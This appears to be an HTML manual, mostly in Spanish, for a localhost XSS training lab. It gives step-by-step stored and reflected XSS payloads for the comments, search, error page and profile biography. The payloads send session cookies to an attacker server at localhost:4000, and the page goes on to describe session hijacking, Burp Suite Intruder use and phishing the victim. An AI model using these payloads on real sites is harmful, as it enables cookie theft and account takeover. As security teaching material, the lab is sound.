@@ -1,0 +1,289 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instrucciones de Ataque XSS</title>
+    <style>
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', 'Helvetica Neue', Arial, sans-serif;
+            background: #ffffff;
+            color: #333333;
+            padding: 0;
+            margin: 0;
+            line-height: 1.6;
+        }
+        .header {
+            background: #1a1a1a;
+            color: white;
+            padding: 16px 24px;
+            border-bottom: 1px solid #e5e5e5;
+        }
+        .header h1 {
+            margin: 0;
+            font-size: 20px;
+            font-weight: 600;
+        }
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 40px 24px;
+        }
+        h1 {
+            color: #333;
+            font-size: 32px;
+            margin-bottom: 8px;
+            font-weight: 600;
+        }
+        h2 {
+            color: #333;
+            font-size: 24px;
+            font-weight: 600;
+            margin-top: 40px;
+            margin-bottom: 16px;
+            padding-bottom: 8px;
+            border-bottom: 1px solid #e5e5e5;
+        }
+        .payload {
+            background: #f6f8fa;
+            border: 1px solid #d0d7de;
+            border-radius: 6px;
+            padding: 16px;
+            margin: 16px 0;
+            overflow-x: auto;
+        }
+        .payload-title {
+            color: #0969da;
+            font-weight: 600;
+            margin-bottom: 8px;
+            font-size: 14px;
+        }
+        code {
+            background: #f6f8fa;
+            color: #24292f;
+            padding: 2px 6px;
+            border-radius: 3px;
+            font-size: 13px;
+            font-family: 'SF Mono', Consolas, Monaco, monospace;
+        }
+        .warning {
+            background: #fff3cd;
+            color: #856404;
+            padding: 16px;
+            border-radius: 6px;
+            border-left: 4px solid #ff8c00;
+            margin: 24px 0;
+            font-weight: 500;
+        }
+        .step {
+            background: #ffffff;
+            padding: 16px;
+            margin: 12px 0;
+            border-left: 3px solid #0969da;
+            border: 1px solid #e5e5e5;
+            border-radius: 6px;
+        }
+        .step-number {
+            color: #0969da;
+            font-weight: 600;
+            font-size: 14px;
+            margin-bottom: 8px;
+        }
+    </style>
+</head>
+<body>
+    <div class="header">
+        <h1>XSS Attack Manual</h1>
+    </div>
+    <div class="container">
+        <div class="warning">
+            FOR EDUCATIONAL PURPOSES ONLY - ETHICAL USE REQUIRED
+        </div>
+
+        <h2>Attack Scenario</h2>
+        <p>
+            El objetivo es robar la cookie de sesión de la víctima y secuestrar su sesión en la aplicación vulnerable.
+            La víctima está autenticada en <code>http://localhost:3000</code> con una cookie <code>sessionId</code> que NO tiene el flag HttpOnly.
+        </p>
+
+        <h2>Vector 1: Stored XSS - Comments</h2>
+        <div class="step">
+            <div class="step-number">PASO 1:</div>
+            Entra a la aplicación vulnerable (localhost:3000) y autentícate con cualquier usuario
+        </div>
+        <div class="step">
+            <div class="step-number">PASO 2:</div>
+            Ve a la sección de "Comentarios"
+        </div>
+        <div class="step">
+            <div class="step-number">PASO 3:</div>
+            Publica uno de estos payloads maliciosos:
+        </div>
+
+        <div class="payload">
+            <div class="payload-title">Payload 1: Simple alert (test)</div>
+            <code>&lt;img src=x onerror=alert('XSS!')&gt;</code>
+        </div>
+
+        <div class="payload">
+            <div class="payload-title">Payload 2: Cookie stealing with fetch (WORKS)</div>
+            <code>&lt;img src=x onerror="fetch('http://localhost:4000/steal?c='+document.cookie)"&gt;</code>
+        </div>
+
+        <div class="payload">
+            <div class="payload-title">Payload 3: Cookie stealing with Image object</div>
+            <code>&lt;img src=x onerror="new Image().src='http://localhost:4000/steal?c='+document.cookie"&gt;</code>
+        </div>
+
+        <div class="payload">
+            <div class="payload-title">Payload 4: Using iframe with javascript URL</div>
+            <code>&lt;iframe src="javascript:fetch('http://localhost:4000/steal?c='+document.cookie)"&gt;</code>
+        </div>
+
+        <div class="step">
+            <div class="step-number">PASO 4:</div>
+            Cuando la víctima cargue la página de comentarios, el script se ejecutará automáticamente y robará su cookie
+        </div>
+
+        <h2>Vector 2: Reflected XSS - Search</h2>
+        <div class="step">
+            <div class="step-number">PASO 1:</div>
+            Crea una URL maliciosa con el payload en el parámetro de búsqueda
+        </div>
+
+        <div class="payload">
+            <div class="payload-title">URL con Reflected XSS:</div>
+            <code>http://localhost:3000/?search=&lt;img src=x onerror="fetch('http://localhost:4000/steal?c='+document.cookie)"&gt;</code>
+        </div>
+
+        <div class="step">
+            <div class="step-number">PASO 2:</div>
+            Convence a la víctima de hacer click en el link (phishing, ingeniería social, etc.)
+        </div>
+
+        <div class="step">
+            <div class="step-number">PASO 3:</div>
+            Cuando la víctima haga click, el payload se ejecutará inmediatamente
+        </div>
+
+        <h2>Vector 3: Reflected XSS - Error Page</h2>
+        <div class="payload">
+            <div class="payload-title">Malicious URL (Method 1 - Image):</div>
+            <code>http://localhost:3000/error?message=&lt;img src=x onerror="fetch('http://localhost:4000/steal?c='+document.cookie)"&gt;</code>
+        </div>
+        <div class="payload">
+            <div class="payload-title">Malicious URL (Method 2 - Iframe):</div>
+            <code>http://localhost:3000/error?message=&lt;iframe src="javascript:fetch('http://localhost:4000/steal?c='+document.cookie)"&gt;</code>
+        </div>
+
+        <h2>Vector 4: Stored XSS - Profile Biography</h2>
+        <div class="step">
+            <div class="step-number">STEP 1:</div>
+            Authenticate in the application
+        </div>
+        <div class="step">
+            <div class="step-number">STEP 2:</div>
+            Go to "Profile" section
+        </div>
+        <div class="step">
+            <div class="step-number">STEP 3:</div>
+            Update your biography with this payload:
+        </div>
+
+        <div class="payload">
+            <div class="payload-title">Biography payload:</div>
+            <code>&lt;img src=x onerror="fetch('http://localhost:4000/steal?c='+document.cookie)"&gt;</code>
+        </div>
+
+        <div class="step">
+            <div class="step-number">STEP 4:</div>
+            Now open another browser (or incognito window) and login with a DIFFERENT user
+        </div>
+        <div class="step">
+            <div class="step-number">STEP 5:</div>
+            Go to the "Users" tab - you'll see a list of all users
+        </div>
+        <div class="step">
+            <div class="step-number">STEP 6:</div>
+            Click on the user whose biography contains the XSS payload
+        </div>
+        <div class="step">
+            <div class="step-number">RESULT:</div>
+            When the victim views your profile, the payload executes and steals their cookie!
+        </div>
+
+        <h2>Complete Exploitation: Session Hijacking</h2>
+        <div class="step">
+            <div class="step-number">PASO 1:</div>
+            Ejecuta cualquiera de los payloads anteriores para robar la cookie de la víctima
+        </div>
+        <div class="step">
+            <div class="step-number">PASO 2:</div>
+            Ve al panel de control del atacante: <code>http://localhost:4000/panel.html</code>
+        </div>
+        <div class="step">
+            <div class="step-number">PASO 3:</div>
+            Copia la sessionId robada
+        </div>
+        <div class="step">
+            <div class="step-number">PASO 4:</div>
+            Ve a la aplicación vulnerable en modo incógnito o cierra sesión
+        </div>
+        <div class="step">
+            <div class="step-number">PASO 5:</div>
+            Autentícate con cualquier usuario y ve a la sección "Session Hijacking"
+        </div>
+        <div class="step">
+            <div class="step-number">PASO 6:</div>
+            Pega la sessionId robada y haz click en "Secuestrar Sesión"
+        </div>
+        <div class="step">
+            <div class="step-number">¡ÉXITO!</div>
+            Ahora tienes acceso a la cuenta de la víctima sin conocer su contraseña
+        </div>
+
+        <h2>Using Burp Suite</h2>
+        <div class="step">
+            <div class="step-number">CONFIGURACIÓN:</div>
+            <ol style="margin-left: 20px; margin-top: 10px;">
+                <li>Abre Burp Suite</li>
+                <li>Configura el proxy del navegador a 127.0.0.1:8080</li>
+                <li>Activa el intercept</li>
+            </ol>
+        </div>
+        <div class="step">
+            <div class="step-number">INTERCEPT & MODIFY:</div>
+            Intercepta requests POST a /api/comments o /api/profile y modifica el body para inyectar payloads
+        </div>
+        <div class="step">
+            <div class="step-number">REPEATER:</div>
+            Usa el Repeater para probar diferentes payloads sin recargar la página
+        </div>
+        <div class="step">
+            <div class="step-number">INTRUDER:</div>
+            Configura un ataque con múltiples payloads XSS para encontrar el que funcione
+        </div>
+
+        <h2>📊 VERIFICAR ÉXITO DEL ATAQUE</h2>
+        <div class="payload">
+            <div class="payload-title">Consola del servidor atacante:</div>
+            Verás un mensaje: <code>🚨 COOKIE ROBADA!</code> con los detalles
+        </div>
+        <div class="payload">
+            <div class="payload-title">Panel web:</div>
+            <code>http://localhost:4000/panel.html</code> mostrará todas las cookies capturadas
+        </div>
+        <div class="payload">
+            <div class="payload-title">Browser DevTools:</div>
+            Abre la consola (F12) y verás las requests salientes a localhost:4000
+        </div>
+
+        <div class="warning">
+            🎓 OBJETIVOS DE APRENDIZAJE:<br>
+            Comprender cómo funcionan los ataques XSS<br>
+            Aprender a proteger aplicaciones contra XSS<br>
+            Practicar técnicas de pentesting de forma ética
+        </div>
+    </div>
+</body>
+</html>
